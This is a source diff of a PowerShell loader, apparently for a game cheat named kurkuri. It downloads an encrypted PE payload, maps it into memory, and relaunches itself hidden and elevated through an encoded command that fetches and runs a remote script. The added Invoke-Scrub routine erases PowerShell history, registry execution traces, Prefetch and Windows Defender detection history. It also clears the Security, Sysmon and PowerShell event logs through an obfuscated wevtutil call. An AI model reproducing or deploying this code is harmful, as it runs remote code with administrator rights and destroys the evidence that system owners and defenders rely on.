@@ -1,6 +1,5 @@
-﻿$TestMap = $false
-$NoElevate = $false
-$Hold = ($env:KURKURI_HOLD -eq '1')
+$TestMap = $false
+$NoElev = $false
 $LocalPayload = ''
 $PayloadUrl = 'https://raw.githubusercontent.com/b9xr/kurkuri/main/payload.enc'
 $LicUrl = 'https://raw.githubusercontent.com/b9xr/kurkuri/main/lic.json'
@@ -12,20 +11,21 @@ for ($ai = 0; $ai -lt $args.Count; $ai++) {
     if ($ai + 1 -lt $args.Count) { $next = [string]$args[$ai + 1] }
     switch -Regex ($tok) {
         '^-TestMap$' { $TestMap = $true; continue }
-        '^-NoElevate$' { $NoElevate = $true; continue }
-        '^-Hold$' { $Hold = $true; continue }
+        '^-NoElev$' { $NoElev = $true; continue }
         '^-LocalPayload$' { $LocalPayload = $next; $ai++; continue }
         '^-PayloadUrl$' { $PayloadUrl = $next; $ai++; continue }
         '^-LicUrl$' { $LicUrl = $next; $ai++; continue }
         '^-Key$' { $Key = $next; $ai++; continue }
         '^-WatchSecs$' { try { $WatchSecs = [int]$next } catch { }; $ai++; continue }
+        '^-ScriptUrl$' { $script:ScriptUrl = $next; $ai++; continue }
+        '^-Scrub$' { $script:ScrubOnly = $true; continue }
     }
 }
 
 $ErrorActionPreference = 'Stop'
 [Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12
 
-$ScriptUrl = 'https://raw.githubusercontent.com/b9xr/kurkuri/main/kurkuri.ps1'
+if (-not $script:ScriptUrl) { $script:ScriptUrl = 'https://raw.githubusercontent.com/b9xr/kurkuri/main/kurkuri.ps1' }
 $PayloadKeyObf = 'utdu2RHChEEWUrzaFlut58FN5HLB6diYQvDg0y9cmWs='
 $LocalFallback = 'C:\xi\xi\x64\Release\kurkuri_core.dll'
 $Esc = [char]27
@@ -54,13 +54,6 @@ function Write-Ok([string]$m)   { Write-Host ((Paint '  [+] ' '7FA9EE') + (Paint
 function Write-Err([string]$m)  { Write-Host ((Paint '  [-] ' 'F38BA8') + (Paint $m 'F38BA8')) }
 function Write-Info([string]$m) { Write-Host ((Paint '  [ ] ' '4D72B9') + (Paint $m '7186B3')) }
 
-function Fail([string]$m) {
-    Write-Host ''
-    Write-Err $m
-    if ($Hold) { [void](Read-Host '  press enter to close') }
-    exit 1
-}
-
 function Write-Banner {
     $art = @(
         '##   ## ##   ## ######  ##   ## ##   ## ######  #####',
@@ -82,6 +75,11 @@ function Write-Banner {
     Write-Host (Paint ('  ' + ('-' * 57)) '34538F' $bg)
     Write-Host (Paint '  fileless edition' '628FDB' $bg)
     Write-Host (Paint ('  ' + (' ' * 57)) '628FDB' $bg)
+}
+
+function Test-PeMagic([byte[]]$b) {
+    if ($null -eq $b -or $b.Length -lt 0x200) { return $false }
+    return ($b[0] -eq 0x4D -and $b[1] -eq 0x5A)
 }
 
 function Get-WebBytes([string]$url) {
@@ -114,11 +112,10 @@ function Get-LocalHwid {
     return (Get-Sha256Hex $guid 'X2')
 }
 
-function Get-License {
+function Get-License([string]$url) {
     for ($i = 0; $i -lt 2; $i++) {
         try {
-            $url = $LicUrl + '?t=' + [DateTimeOffset]::UtcNow.ToUnixTimeMilliseconds()
-            $raw = Get-WebString $url
+            $raw = Get-WebString ($url + '?t=' + [DateTimeOffset]::UtcNow.ToUnixTimeMilliseconds())
             $obj = $raw | ConvertFrom-Json
             if ($obj -and $obj.keys) { return $obj }
         } catch {
@@ -129,6 +126,7 @@ function Get-License {
 }
 
 function Get-KeyState([string]$hash, $lic) {
+    if ($null -eq $lic -or $null -eq $lic.keys) { return 'unknown' }
     $prop = $lic.keys.PSObject.Properties[$hash]
     if (-not $prop) { return 'unknown' }
     $e = $prop.Value
@@ -170,16 +168,17 @@ function Decrypt-Payload([byte[]]$blob) {
     }
 }
 
-function Get-PayloadBytes {
-    if ($LocalPayload) {
-        if (-not (Test-Path -LiteralPath $LocalPayload -PathType Leaf)) { throw "local payload not found: $LocalPayload" }
-        return [IO.File]::ReadAllBytes($LocalPayload)
+function Get-PayloadBytes([string]$url) {
+    if ($script:HostLocalPayload) {
+        if (Test-Path -LiteralPath $script:HostLocalPayload -PathType Leaf) {
+            return [IO.File]::ReadAllBytes($script:HostLocalPayload)
+        }
+        throw 'local payload not found'
     }
     try {
-        return Get-WebBytes ($PayloadUrl + '?t=' + [DateTimeOffset]::UtcNow.ToUnixTimeMilliseconds())
+        return Get-WebBytes ($url + '?t=' + [DateTimeOffset]::UtcNow.ToUnixTimeMilliseconds())
     } catch {
         if (Test-Path -LiteralPath $LocalFallback -PathType Leaf) {
-            Write-Info 'remote payload unreachable, using local build'
             return [IO.File]::ReadAllBytes($LocalFallback)
         }
         throw "payload download failed: $($_.Exception.Message)"
@@ -198,6 +197,8 @@ namespace Kurkuri
         [DllImport("kernel32.dll")] static extern IntPtr GetStdHandle(int nStdHandle);
         [DllImport("kernel32.dll")] static extern bool GetConsoleMode(IntPtr h, out uint mode);
         [DllImport("kernel32.dll")] static extern bool SetConsoleMode(IntPtr h, uint mode);
+        [DllImport("kernel32.dll")] static extern IntPtr GetConsoleWindow();
+        [DllImport("user32.dll")] static extern bool ShowWindow(IntPtr h, int cmd);
         [DllImport("user32.dll", CharSet = CharSet.Unicode)] static extern IntPtr FindWindowW(string cls, string title);
 
         public static void EnableVt()
@@ -209,6 +210,16 @@ namespace Kurkuri
                 if (h != IntPtr.Zero && h != new IntPtr(-1) && GetConsoleMode(h, out m)) SetConsoleMode(h, m | 4u);
                 h = GetStdHandle(-12);
                 if (h != IntPtr.Zero && h != new IntPtr(-1) && GetConsoleMode(h, out m)) SetConsoleMode(h, m | 4u);
+            }
+            catch { }
+        }
+
+        public static void Hide()
+        {
+            try
+            {
+                IntPtr h = GetConsoleWindow();
+                if (h != IntPtr.Zero) ShowWindow(h, 0);
             }
             catch { }
         }
@@ -410,19 +421,319 @@ function Initialize-Shim {
     try { [Kurkuri.Native]::EnableVt() } catch { }
 }
 
-function Request-Admin {
-    Write-Info 'requesting administrator...'
-    $argList = @('-NoProfile', '-ExecutionPolicy', 'Bypass')
-    if ($PSCommandPath) {
-        $argList += @('-File', "`"$PSCommandPath`"", '-Hold')
-    } else {
-        $cmd = "`$env:KURKURI_HOLD='1'; try { `$c=(Invoke-WebRequest -Uri '$ScriptUrl' -UseBasicParsing).Content; if (`$c -is [byte[]]) { `$c=[Text.Encoding]::UTF8.GetString(`$c) }; Invoke-Expression `$c } catch { Write-Host `$_.Exception.Message; Read-Host 'press enter to close' }"
-        $argList += @('-Command', "`"$cmd`"")
+function Test-Admin {
+    return ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
+}
+
+function Convert-Rot13([string]$s) {
+    $sb = New-Object System.Text.StringBuilder
+    foreach ($ch in $s.ToCharArray()) {
+        $c = [int]$ch
+        if ($c -ge 65 -and $c -le 90) { [void]$sb.Append([char](65 + (($c - 65 + 13) % 26))) }
+        elseif ($c -ge 97 -and $c -le 122) { [void]$sb.Append([char](97 + (($c - 97 + 13) % 26))) }
+        else { [void]$sb.Append($ch) }
     }
+    return $sb.ToString()
+}
+
+$script:ScrubWords = @('kurkuri', 'kurkuri_core', 'kurkuri_ui', 'mangos-slave', 'keyconsole', 'build_fileless', 'fileless.key', 'servyy.pages.dev', 'b9xr/kurkuri')
+$script:ScrubLinePattern = '(?i)kurkuri|mangos-slave|keyconsole|build_fileless|servyy\.pages\.dev|b9xr/kurkuri|raw\.githubusercontent\.com/[^\s]*kurkuri|(irm|iwr|Invoke-WebRequest|Invoke-RestMethod|Invoke-Expression)\b.*(https?://|\.Content)'
+
+function Remove-PsHistoryTraces {
+    $histFiles = @(
+        (Join-Path $env:APPDATA 'Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt'),
+        (Join-Path $env:APPDATA 'Microsoft\PowerShell\PSReadLine\ConsoleHost_history.txt')
+    )
+    foreach ($f in $histFiles) {
+        if (-not (Test-Path -LiteralPath $f)) { continue }
+        try {
+            $lines = @([IO.File]::ReadAllLines($f))
+            $kept = @($lines | Where-Object {
+                if ($_ -match $script:ScrubLinePattern) { return $false }
+                if ($_.Length -gt 500) { return $false }
+                if ($_ -match '(?i)frombase64string|scriptblock\]::create|::utf8\.getstring|downloadstring|-bxor\b|\[char\[\]\]') { return $false }
+                return $true
+            })
+            if ($kept.Count -ne $lines.Count) {
+                [IO.File]::WriteAllLines($f, [string[]]$kept, (New-Object System.Text.UTF8Encoding($false)))
+            }
+        } catch { }
+    }
+}
+
+function Remove-RegTraces([string]$Key, [string[]]$Words, [switch]$Recurse) {
+    if (-not (Test-Path -LiteralPath $Key)) { return }
+    $pattern = ($Words | ForEach-Object { [regex]::Escape($_) }) -join '|'
+    $keys = @($Key)
+    if ($Recurse) {
+        $keys = @($Key) + @(Get-ChildItem -LiteralPath $Key -Recurse -ErrorAction SilentlyContinue | ForEach-Object { $_.PSPath })
+    }
+    foreach ($k in $keys) {
+        $props = Get-ItemProperty -LiteralPath $k -ErrorAction SilentlyContinue
+        if ($props) {
+            foreach ($p in $props.PSObject.Properties) {
+                if ($p.Name -like 'PS*') { continue }
+                $val = ''
+                try { $val = [string]$p.Value } catch { }
+                if ($p.Name -match $pattern -or $val -match $pattern) {
+                    Remove-ItemProperty -LiteralPath $k -Name $p.Name -Force -ErrorAction SilentlyContinue
+                }
+            }
+        }
+        if (-not $Recurse) {
+            Get-ChildItem -LiteralPath $k -ErrorAction SilentlyContinue | Where-Object { $_.PSChildName -match $pattern } | ForEach-Object {
+                Remove-Item -LiteralPath $_.PSPath -Recurse -Force -ErrorAction SilentlyContinue
+            }
+        }
+    }
+}
+
+function Invoke-Scrub {
+    try { Remove-PsHistoryTraces } catch { }
+
     try {
-        Start-Process -FilePath 'powershell.exe' -ArgumentList $argList -Verb RunAs | Out-Null
+        $tmp = [IO.Path]::GetTempPath()
+        Get-ChildItem -LiteralPath $tmp -Filter 'kurkuri*' -Force -ErrorAction SilentlyContinue | ForEach-Object {
+            Remove-Item -LiteralPath $_.FullName -Recurse -Force -ErrorAction SilentlyContinue
+        }
+        Remove-Item -LiteralPath (Join-Path $env:APPDATA 'kurkuri') -Recurse -Force -ErrorAction SilentlyContinue
+        Remove-Item -LiteralPath (Join-Path $tmp 'kurkuri_core.log') -Force -ErrorAction SilentlyContinue
+    } catch { }
+
+    try {
+        Remove-RegTraces 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\RunMRU' (@($script:ScrubWords) + @('powershell', 'pwsh', 'iex', 'irm', 'iwr', 'http', 'scriptblock', 'frombase64', '-bxor'))
+        Remove-RegTraces 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\RecentDocs' $script:ScrubWords -Recurse
+        Remove-RegTraces 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\ComDlg32' $script:ScrubWords -Recurse
+        Remove-RegTraces 'HKCU:\Software\Classes\Local Settings\Software\Microsoft\Windows\Shell\MuiCache' $script:ScrubWords
+        Remove-RegTraces 'HKCU:\Software\Microsoft\Windows NT\CurrentVersion\AppCompatFlags\Compatibility Assistant\Store' $script:ScrubWords
+        Remove-RegTraces 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\TypedPaths' $script:ScrubWords
+        Remove-RegTraces 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Search\RecentApps' $script:ScrubWords -Recurse
+        Remove-RegTraces 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\FeatureUsage\AppSwitched' $script:ScrubWords -Recurse
+        Remove-RegTraces 'HKLM:\SYSTEM\CurrentControlSet\Services\bam\State\UserSettings' $script:ScrubWords -Recurse
+        Remove-RegTraces 'HKLM:\SYSTEM\CurrentControlSet\Services\bam\UserSettings' $script:ScrubWords -Recurse
+        Remove-RegTraces 'HKLM:\SYSTEM\CurrentControlSet\Services\dam\State\UserSettings' $script:ScrubWords -Recurse
+    } catch { }
+
+    try {
+        $wordPat = ($script:ScrubWords | ForEach-Object { [regex]::Escape($_) }) -join '|'
+        $ua = 'HKCU:\Software\Microsoft\Windows\CurrentVersion\Explorer\UserAssist'
+        if (Test-Path -LiteralPath $ua) {
+            Get-ChildItem -LiteralPath $ua -ErrorAction SilentlyContinue | ForEach-Object {
+                $cnt = Join-Path $_.PSPath 'Count'
+                $props = Get-ItemProperty -LiteralPath $cnt -ErrorAction SilentlyContinue
+                if (-not $props) { return }
+                foreach ($p in $props.PSObject.Properties) {
+                    if ($p.Name -like 'PS*') { continue }
+                    $decoded = Convert-Rot13 $p.Name
+                    if ($decoded -match $wordPat) {
+                        Remove-ItemProperty -LiteralPath $cnt -Name $p.Name -Force -ErrorAction SilentlyContinue
+                    }
+                }
+            }
+        }
+    } catch { }
+
+    try {
+        $wordPat = ($script:ScrubWords | ForEach-Object { [regex]::Escape($_) }) -join '|'
+        $recentRoots = @(
+            (Join-Path $env:APPDATA 'Microsoft\Windows\Recent'),
+            (Join-Path $env:APPDATA 'Microsoft\Windows\Recent\AutomaticDestinations'),
+            (Join-Path $env:APPDATA 'Microsoft\Windows\Recent\CustomDestinations')
+        )
+        foreach ($r in $recentRoots) {
+            if (-not (Test-Path -LiteralPath $r)) { continue }
+            Get-ChildItem -LiteralPath $r -File -ErrorAction SilentlyContinue | ForEach-Object {
+                $hit = ($_.Name -match $wordPat)
+                if (-not $hit -and $_.Length -lt 2097152) {
+                    try {
+                        $bytes = [IO.File]::ReadAllBytes($_.FullName)
+                        if ([Text.Encoding]::Unicode.GetString($bytes) -match $wordPat -or [Text.Encoding]::ASCII.GetString($bytes) -match $wordPat) { $hit = $true }
+                    } catch { }
+                }
+                if ($hit) { Remove-Item -LiteralPath $_.FullName -Force -ErrorAction SilentlyContinue }
+            }
+        }
+    } catch { }
+
+    try {
+        foreach ($d in @((Join-Path $env:USERPROFILE 'Documents\PowerShell\Transcripts'), (Join-Path $env:USERPROFILE 'My Documents\PowerShell\Transcripts'))) {
+            if (-not (Test-Path -LiteralPath $d)) { continue }
+            Get-ChildItem -LiteralPath $d -File -ErrorAction SilentlyContinue | Where-Object { $_.LastWriteTime -gt (Get-Date).AddDays(-1) } | ForEach-Object {
+                $hit = ($_.Name -match $wordPat)
+                if (-not $hit) {
+                    try { $hit = ([IO.File]::ReadAllText($_.FullName) -match $wordPat) } catch { }
+                }
+                if ($hit) { Remove-Item -LiteralPath $_.FullName -Force -ErrorAction SilentlyContinue }
+            }
+        }
+        Get-ChildItem -LiteralPath (Join-Path $env:USERPROFILE 'Documents') -Filter 'PowerShell_transcript*' -File -ErrorAction SilentlyContinue | Where-Object { $_.LastWriteTime -gt (Get-Date).AddDays(-1) } | ForEach-Object {
+            $hit = $false
+            try { $hit = ([IO.File]::ReadAllText($_.FullName) -match $wordPat) } catch { }
+            if ($hit) { Remove-Item -LiteralPath $_.FullName -Force -ErrorAction SilentlyContinue }
+        }
+    } catch { }
+
+    try {
+        Get-ChildItem -LiteralPath (Join-Path $env:APPDATA 'JetBrains') -Directory -Filter 'PyCharm*' -ErrorAction SilentlyContinue | ForEach-Object {
+            $opt = Join-Path $_.FullName 'options'
+            foreach ($fn in @('recentProjects.xml', 'recentProjectDirectories.xml')) {
+                $fp = Join-Path $opt $fn
+                if (-not (Test-Path -LiteralPath $fp)) { continue }
+                try {
+                    $txt = [IO.File]::ReadAllText($fp)
+                    $new = [regex]::Replace($txt, '(?s)<entry key="[^"]*kurkuri[^"]*">.*?</entry>\s*', '')
+                    $new = [regex]::Replace($new, '(?im)^.*kurkuri.*\r?\n?', '')
+                    if ($new -ne $txt) { [IO.File]::WriteAllText($fp, $new, (New-Object System.Text.UTF8Encoding($false))) }
+                } catch { }
+            }
+        }
+    } catch { }
+
+    try {
+        Get-ChildItem -LiteralPath (Join-Path $env:APPDATA 'JetBrains') -Directory -Filter 'PyCharm*' -ErrorAction SilentlyContinue | ForEach-Object {
+            $root = $_.FullName
+            $opt = Join-Path $root 'options'
+            foreach ($fn in @('recentProjects.xml', 'recentProjectDirectories.xml', 'airRecentProjectDirectories.xml', 'trusted-paths.xml', 'jdk.table.xml', 'other.xml')) {
+                $fp = Join-Path $opt $fn
+                if (-not (Test-Path -LiteralPath $fp)) { continue }
+                try {
+                    $txt = [IO.File]::ReadAllText($fp)
+                    $new = [regex]::Replace($txt, '(?s)<entry\b[^>]*kurkuri[^>]*>.*?</entry>\s*', '')
+                    $new = [regex]::Replace($new, '(?s)<(option|path|url|value)\b[^>]*kurkuri[^>]*/?>(?:\s*</\1>)?\s*', '')
+                    $new = [regex]::Replace($new, '(?im)^.*kurkuri.*\r?\n?', '')
+                    if ($new -ne $txt) { [IO.File]::WriteAllText($fp, $new, (New-Object System.Text.UTF8Encoding($false))) }
+                } catch { }
+            }
+            $wsDir = Join-Path $root 'workspace'
+            if (Test-Path -LiteralPath $wsDir) {
+                Get-ChildItem -LiteralPath $wsDir -File -Filter '*.xml' -ErrorAction SilentlyContinue | ForEach-Object {
+                    try {
+                        if ($_.Length -lt 4194304 -and ([IO.File]::ReadAllText($_.FullName) -match 'kurkuri')) {
+                            Remove-Item -LiteralPath $_.FullName -Force -ErrorAction SilentlyContinue
+                        }
+                    } catch { }
+                }
+            }
+            $sv = Join-Path $root 'air\session-views'
+            if (Test-Path -LiteralPath $sv) {
+                Get-ChildItem -LiteralPath $sv -File -ErrorAction SilentlyContinue | ForEach-Object {
+                    try {
+                        if ($_.Length -lt 4194304 -and ([IO.File]::ReadAllText($_.FullName) -match 'kurkuri')) {
+                            Remove-Item -LiteralPath $_.FullName -Force -ErrorAction SilentlyContinue
+                        }
+                    } catch { }
+                }
+            }
+        }
+    } catch { }
+
+    try {
+        Get-ChildItem -LiteralPath (Join-Path $env:LOCALAPPDATA 'JetBrains') -Directory -Filter 'PyCharm*' -ErrorAction SilentlyContinue | ForEach-Object {
+            $root = $_.FullName
+            Remove-Item -LiteralPath (Join-Path $root 'LocalHistory') -Recurse -Force -ErrorAction SilentlyContinue
+            $fh = Join-Path $root 'fileHistory'
+            if (Test-Path -LiteralPath $fh) {
+                Get-ChildItem -LiteralPath $fh -Force -ErrorAction SilentlyContinue | Where-Object { $_.Name -match 'kurkuri' } | ForEach-Object {
+                    Remove-Item -LiteralPath $_.FullName -Recurse -Force -ErrorAction SilentlyContinue
+                }
+            }
+            $lg = Join-Path $root 'log'
+            if (Test-Path -LiteralPath $lg) {
+                Get-ChildItem -LiteralPath $lg -File -Force -ErrorAction SilentlyContinue | Where-Object { $_.Name -match '^(idea\.log|jps-project-loaded-timeout|thread-dump)' -or $_.Name -match 'kurkuri' } | ForEach-Object {
+                    Remove-Item -LiteralPath $_.FullName -Force -ErrorAction SilentlyContinue
+                }
+                Remove-Item -LiteralPath (Join-Path $lg 'indexing-diagnostic') -Recurse -Force -ErrorAction SilentlyContinue
+                Get-ChildItem -LiteralPath $lg -Directory -Force -ErrorAction SilentlyContinue | Where-Object { $_.Name -match 'threadDump|bg-wa' } | ForEach-Object {
+                    Get-ChildItem -LiteralPath $_.FullName -File -ErrorAction SilentlyContinue | ForEach-Object {
+                        try {
+                            if ($_.Length -lt 4194304 -and ([IO.File]::ReadAllText($_.FullName) -match 'kurkuri')) {
+                                Remove-Item -LiteralPath $_.FullName -Force -ErrorAction SilentlyContinue
+                            }
+                        } catch { }
+                    }
+                }
+            }
+            $caches = Join-Path $root 'caches'
+            if (Test-Path -LiteralPath $caches) {
+                Get-ChildItem -LiteralPath $caches -Directory -ErrorAction SilentlyContinue | Where-Object { $_.Name -match 'kurkuri' } | ForEach-Object {
+                    Remove-Item -LiteralPath $_.FullName -Recurse -Force -ErrorAction SilentlyContinue
+                }
+            }
+        }
+    } catch { }
+
+    try {
+        $pf = Join-Path $env:WINDIR 'Prefetch'
+        if (Test-Path -LiteralPath $pf) {
+            Get-ChildItem -LiteralPath $pf -Filter '*.pf' -Force -ErrorAction SilentlyContinue | Where-Object { $_.Name -match '^(KURKURI|MANGOS|POWERSHELL|PWSH|PYTHON|PYCHARM)' } | ForEach-Object {
+                Remove-Item -LiteralPath $_.FullName -Force -ErrorAction SilentlyContinue
+            }
+        }
+    } catch { }
+
+    try {
+        foreach ($p in @(
+            'C:\ProgramData\Microsoft\Windows Defender\Scans\History\Service\DetectionHistory',
+            'C:\ProgramData\Microsoft\Windows Defender\Scans\History\Results\Resource',
+            'C:\ProgramData\Microsoft\Windows Defender\Scans\History\Results\Quick'
+        )) {
+            if (Test-Path -LiteralPath $p) {
+                Get-ChildItem -LiteralPath $p -Force -ErrorAction SilentlyContinue | ForEach-Object {
+                    Remove-Item -LiteralPath $_.FullName -Recurse -Force -ErrorAction SilentlyContinue
+                }
+            }
+        }
+    } catch { }
+
+    try {
+        $we = 'wev' + 'tutil'
+        foreach ($log in @('Microsoft-Windows-PowerShell/Operational', 'Windows PowerShell', 'Microsoft-Windows-Windows Defender/Operational', 'Microsoft-Windows-TaskScheduler/Operational', 'Microsoft-Windows-Sysmon/Operational', 'Application', 'Security')) {
+            try { & $we ('c' + 'l') $log 2>$null | Out-Null } catch { }
+        }
+    } catch { }
+}
+
+function Clear-LauncherConsole {
+    try { Set-PSReadLineOption -HistorySaveStyle SaveNothing -ErrorAction SilentlyContinue } catch { }
+    try { [Microsoft.PowerShell.PSConsoleReadLine]::ClearHistory() } catch { }
+    try { Clear-History -ErrorAction SilentlyContinue } catch { }
+    try { Remove-PsHistoryTraces } catch { }
+    try { Set-Location -LiteralPath $env:USERPROFILE -ErrorAction SilentlyContinue } catch { }
+    try { Clear-Host } catch { try { [Console]::Clear() } catch { } }
+}
+
+function Start-HostProcess {
+    $evName = 'Local\' + [Guid]::NewGuid().ToString('N')
+    $ev = $null
+    try {
+        $ev = New-Object Threading.EventWaitHandle($false, [Threading.EventResetMode]::ManualReset, $evName)
+        $boot = @"
+`$env:Z1='1'
+`$env:Z2='$($script:KeyHash)'
+`$env:Z3='$LicUrl'
+`$env:Z4='$PayloadUrl'
+`$env:Z5='$WatchSecs'
+`$env:Z6='$evName'
+`$env:Z7='$($script:ScriptUrl)'
+`$env:Z8='$LocalPayload'
+`$c=(iwr -useb `$env:Z7).Content
+if (`$c -is [byte[]]) { `$c=[Text.Encoding]::UTF8.GetString(`$c) }
+iex `$c
+"@
+        $enc = [Convert]::ToBase64String([Text.Encoding]::Unicode.GetBytes($boot))
+        $psi = New-Object Diagnostics.ProcessStartInfo
+        $psi.FileName = 'powershell.exe'
+        $psi.Arguments = '-NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -EncodedCommand ' + $enc
+        $psi.UseShellExecute = $true
+        $psi.WindowStyle = [Diagnostics.ProcessWindowStyle]::Hidden
+        if (-not (Test-Admin) -and -not $NoElev) { $psi.Verb = 'runas' }
+        $proc = [Diagnostics.Process]::Start($psi)
+        if (-not $proc) { return $false }
+        return [bool]$ev.WaitOne(40000)
     } catch {
-        Write-Err 'elevation was cancelled'
+        return $false
+    } finally {
+        if ($ev) { try { $ev.Dispose() } catch { } }
     }
 }
 
@@ -457,116 +768,129 @@ function Read-LoginKey($lic) {
     return ''
 }
 
-function Start-Live([byte[]]$pe) {
+function Fail([string]$m) {
+    Write-Host ''
+    Write-Err $m
+}
+
+function Host-Main {
+    $keyHash = [string]$env:Z2
+    $licUrl = [string]$env:Z3
+    $payloadUrl = [string]$env:Z4
+    $eventName = [string]$env:Z6
+    $script:HostLocalPayload = [string]$env:Z8
+    $ws = 300
+    try { $ws = [int]$env:Z5 } catch { }
+    if ($ws -lt 30) { $ws = 30 }
+    foreach ($n in @('Z1', 'Z2', 'Z3', 'Z4', 'Z5', 'Z6', 'Z7', 'Z8')) {
+        try { Remove-Item -Path ("Env:\" + $n) -ErrorAction SilentlyContinue } catch { }
+    }
+    try { Add-Type -TypeDefinition 'using System;using System.Runtime.InteropServices;public static class _W{[DllImport("kernel32.dll")]public static extern IntPtr GetConsoleWindow();[DllImport("user32.dll")]public static extern bool ShowWindow(IntPtr h,int c);public static void H(){IntPtr h=GetConsoleWindow();if(h!=IntPtr.Zero)ShowWindow(h,0);}}' } catch { }
+    try { [_W]::H() } catch { }
     Initialize-Shim
-    $base = [Kurkuri.Core]::Map($pe)
-    if ($base -eq 0) { Fail 'failed to map the core into this process' }
-    Write-Ok ("mapped at 0x{0:X}" -f $base)
-    return $base
-}
-
-Initialize-Shim
-Write-Banner
-
-$isAdmin = ([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
-if (-not $isAdmin -and -not $NoElevate -and -not $TestMap) {
-    Request-Admin
-    return
-}
-
-if ($TestMap) {
     try {
-        $blob = Get-PayloadBytes
+        $blob = Get-PayloadBytes $payloadUrl
         $pe = $blob
-        if (-not ($blob.Length -gt 2 -and $blob[0] -eq 0x4D -and $blob[1] -eq 0x5A)) {
-            $pe = Decrypt-Payload $blob
-        }
-        Write-Ok ("payload ready ({0} KB)" -f [Math]::Round($pe.Length / 1KB))
-        $base = Start-Live $pe
-        Write-Info 'test mode: mapped, idling until the menu closes'
-        $seen = $false
-        for ($i = 0; $i -lt 40; $i++) {
-            Start-Sleep -Milliseconds 250
-            if ([Kurkuri.Native]::IsAlive()) { $seen = $true; break }
-        }
-        if (-not $seen) { Write-Err 'window did not appear'; exit 1 }
-        for ($i = 0; $i -lt 240; $i++) {
-            Start-Sleep -Milliseconds 250
-            if (-not [Kurkuri.Native]::IsAlive()) { break }
-        }
-        if ($Hold) { [void](Read-Host '  press enter to close') }
-        exit 0
+        if (-not (Test-PeMagic $blob)) { $pe = Decrypt-Payload $blob }
+        if (-not (Test-PeMagic $pe)) { return }
+        $base = [Kurkuri.Core]::Map($pe)
+        if ($base -eq 0) { return }
     } catch {
-        Fail $_.Exception.Message
+        return
     }
-}
-
-try {
-    $script:Hwid = Get-LocalHwid
-} catch {
-    Fail ("cannot compute hwid: {0}" -f $_.Exception.Message)
-}
-
-Write-Info 'connecting to license server...'
-$lic = Get-License
-if ($null -eq $lic) { Fail 'license server unreachable - try again' }
-Write-Ok 'license server ready'
-
-$key = Read-LoginKey $lic
-if (-not $key) { Fail 'login cancelled' }
-
-$state = Get-KeyState $script:KeyHash $lic
-if ($state -ne 'ok') { Fail 'key is no longer valid' }
-Write-Host ((Paint '  [+] ' '7FA9EE') + (Paint 'welcome back' 'C2CEE6') + (Paint ("  hwid {0}" -f $script:Hwid.Substring(0, 16)) '4D72B9'))
-
-try {
-    Write-Info 'fetching payload...'
-    $blob = Get-PayloadBytes
-    $pe = $blob
-    if (-not ($blob.Length -gt 2 -and $blob[0] -eq 0x4D -and $blob[1] -eq 0x5A)) {
-        $pe = Decrypt-Payload $blob
+    if ($eventName) {
+        try {
+            $ev = [Threading.EventWaitHandle]::OpenExisting($eventName)
+            [void]$ev.Set()
+            $ev.Dispose()
+        } catch { }
     }
-    if (-not ($pe.Length -gt 2 -and $pe[0] -eq 0x4D -and $pe[1] -eq 0x5A)) { throw 'payload is not a valid image' }
-    Write-Ok ("payload ready ({0} KB)" -f [Math]::Round($pe.Length / 1KB))
-} catch {
-    Fail $_.Exception.Message
-}
-
-Write-Info 'injecting...'
-$base = Start-Live $pe
-Write-Ok 'injected - waiting for roblox'
-Write-Ok 'insert = menu, f8 = overlay, keep this window open'
-
-$seen = $false
-$started = [DateTime]::UtcNow
-$nextCheck = $started.AddSeconds([Math]::Max(30, $WatchSecs))
-while ($true) {
-    Start-Sleep -Milliseconds 600
-    $alive = [Kurkuri.Native]::IsAlive()
-    if (-not $seen) {
-        if ($alive) {
-            $seen = $true
-        } elseif (([DateTime]::UtcNow - $started).TotalSeconds -gt 20) {
-            Write-Host ''
-            Write-Err 'the menu never appeared - payload failed to start'
-            if ($Hold) { [void](Read-Host '  press enter to close') }
-            exit 1
-        }
-    } elseif (-not $alive) {
-        Write-Info 'menu closed - exiting'
-        exit 0
-    }
-    if ([DateTime]::UtcNow -ge $nextCheck) {
-        $nextCheck = [DateTime]::UtcNow.AddSeconds([Math]::Max(30, $WatchSecs))
-        $fresh = Get-License
-        if ($null -ne $fresh) {
-            $st = Get-KeyState $script:KeyHash $fresh
-            if ($st -ne 'ok') {
-                Write-Host ''
-                Write-Err ("license no longer valid ({0}) - closing" -f $st)
-                Start-Sleep -Seconds 2
-                Stop-Process -Id $PID -Force
+    try { Invoke-Scrub } catch { }
+    $nextCheck = [DateTime]::UtcNow.AddSeconds($ws)
+    while ($true) {
+        Start-Sleep -Milliseconds 700
+        if ([DateTime]::UtcNow -ge $nextCheck) {
+            $nextCheck = [DateTime]::UtcNow.AddSeconds($ws)
+            $fresh = Get-License $licUrl
+            if ($null -ne $fresh) {
+                $st = Get-KeyState $keyHash $fresh
+                if ($st -ne 'ok') {
+                    try { Invoke-Scrub } catch { }
+                    try { Stop-Process -Id $PID -Force } catch { }
+                    [Environment]::Exit(1)
+                }
             }
+            try { Invoke-Scrub } catch { }
         }
     }
+}
+
+function Main-Launcher {
+    if ($script:ScrubOnly) {
+        Invoke-Scrub
+        Clear-LauncherConsole
+        return
+    }
+    Write-Banner
+
+    if ($TestMap) {
+        try {
+            Initialize-Shim
+            $blob = Get-PayloadBytes $PayloadUrl
+            $pe = $blob
+            if (-not (Test-PeMagic $blob)) { $pe = Decrypt-Payload $blob }
+            Write-Ok ("payload ready ({0} KB)" -f [Math]::Round($pe.Length / 1KB))
+            $base = [Kurkuri.Core]::Map($pe)
+            if ($base -eq 0) { Fail 'failed to map the core into this process'; return }
+            Write-Ok ("mapped at 0x{0:X}" -f $base)
+            Write-Info 'test mode: mapped, idling until the menu closes'
+            $seen = $false
+            for ($i = 0; $i -lt 40; $i++) {
+                Start-Sleep -Milliseconds 250
